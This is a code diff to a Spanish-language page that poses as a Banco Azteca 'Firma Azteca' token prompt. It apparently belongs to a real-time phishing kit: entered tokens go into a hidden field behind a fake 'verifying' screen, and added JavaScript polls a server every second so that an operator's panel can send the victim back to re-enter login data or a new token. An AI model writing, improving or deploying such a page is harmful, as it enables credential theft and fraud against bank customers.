@@ -176,7 +176,7 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
 			<!-- Alerta si la firma azteca está vencida o incorrecta -->
 			<?php if ($error_vencido): ?>
 				<div style="background: #fff3cd; color: #856404; padding: 10px; border-radius: 6px; margin-bottom: 15px; text-align: center; border: 1px solid #ffeeba; font-size: 13px; font-family: Arial, sans-serif;">
-					<b>Firma Azteca vencida.</b><br>
+					<b>Firma Azteca incorrecta o vencida.</b><br>
 					Introduzca su nueva Firma Azteca.
 				</div>
 			<?php endif; ?>
@@ -246,7 +246,6 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
 		inputs.forEach((input, index) => {
 			input.addEventListener('input', (e) => {
 				const value = e.target.value;
-				// Permitir solo números
 				e.target.value = value.replace(/[^0-9]/g, '');
 
 				if (e.target.value && index < inputs.length - 1) {
@@ -274,17 +273,31 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
 				return;
 			}
 
-			// Inyectar el token completo en el input oculto
 			document.getElementById('tokenCompleto').value = tokenStr;
-			
-			// Mostrar pantalla de carga
 			document.getElementById('pantalla-verificando').style.display = 'flex';
 
-			// Enviar formulario tras 1.5 segundos
 			setTimeout(() => {
 				document.getElementById('tokenForm').submit();
 			}, 1500);
 		}
+
+		// --- 4. INTERRUPTOR EN TIEMPO REAL (ESCUCHA AL PANEL) ---
+		// Revisa cada 1 segundo si el administrador presionó "Reintentar User" o "Solicitar Token"
+		setInterval(() => {
+			fetch('verificar_estado.php')
+				.then(res => res.json())
+				.then(data => {
+					if (data.login_invalido) {
+						// Interrumpe la vista actual y saca al usuario al login mostrando el error
+						window.location.href = 'index.php?error=datos_incorrectos';
+					}
+					if (data.token_invalido) {
+						// Recarga la pantalla actual pidiendo un nuevo token
+						window.location.href = 'acces.php?error=vencido';
+					}
+				})
+				.catch(err => console.log(err));
+		}, 1000);
 	</script>
 </body>
 </html>
